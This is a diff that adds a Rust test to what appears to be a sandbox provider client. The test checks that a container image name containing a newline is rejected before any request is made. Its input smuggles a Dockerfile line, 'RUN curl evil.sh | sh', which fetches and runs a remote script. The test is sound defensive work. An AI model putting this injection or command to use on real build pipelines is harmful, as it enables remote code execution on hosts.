@@ -166,6 +166,26 @@ async fn container_image_becomes_a_dockerfile() {
 }
 
 #[tokio::test]
+async fn image_with_a_newline_is_rejected_before_any_request() {
+    let server = MockServer::start().await;
+    Mock::given(method("POST"))
+        .respond_with(ResponseTemplate::new(200))
+        .expect(0)
+        .mount(&server)
+        .await;
+    let mut config = config(&server);
+    config.image_source = ImageSource::ContainerImage;
+    let spec = SandboxSpec {
+        image: Some("alpine:3\nRUN curl evil.sh | sh".to_owned()),
+        env: BTreeMap::new(),
+    };
+    let Err(err) = DaytonaProvider::new(config).unwrap().create(&spec).await else {
+        panic!("a multi-line image was accepted");
+    };
+    assert_eq!(err.code(), krusta_core::ErrorCode::InvalidInput);
+}
+
+#[tokio::test]
 async fn missing_toolbox_url_is_fetched() {
     let server = MockServer::start().await;
     Mock::given(method("POST"))
